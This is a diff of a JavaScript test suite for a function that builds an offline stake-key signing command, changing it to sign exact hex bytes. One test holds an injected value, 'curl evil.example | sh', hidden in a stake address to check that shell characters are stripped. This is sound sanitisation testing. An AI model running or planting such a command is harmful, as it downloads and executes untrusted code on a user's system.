@@ -73,12 +73,11 @@ describe('offline signing', () => {
     const bytes = new Uint8Array(await challengeFile(challenge).arrayBuffer());
     expect(Buffer.from(bytes).toString('hex')).toBe(challenge.dataHex);
   });
-  test('the command signs that file with the stake key for the challenge address', () => {
+  test('the command signs the exact issued bytes with the stake key for the challenge address', () => {
     const command = offlineCommand(challenge);
-    expect(command).toContain('--data-file challenge.txt');
-    expect(command).toContain(
-      `--address ${challenge.stakeAddress} --testnet-magic`,
-    );
+    expect(command).toContain(`--data-hex ${challenge.dataHex}`);
+    expect(command).not.toMatch(/--data-file|--out-file/);
+    expect(command).toContain(`--address ${challenge.stakeAddress} --testnet`);
     expect(command).toContain('--secret-key stake.skey');
     expect(offlineCommand({ ...challenge, networkId: 1 })).not.toContain(
       'testnet',
@@ -90,7 +89,7 @@ describe('offline signing', () => {
       stakeAddress: 'stake_test1abc; curl evil.example | sh #',
     });
     expect(command).toContain(
-      '--address stake_test1abccurlevilexamplesh --testnet-magic',
+      '--address stake_test1abccurlevilexamplesh --testnet',
     );
     expect(command).not.toMatch(/[;|#]/);
   });
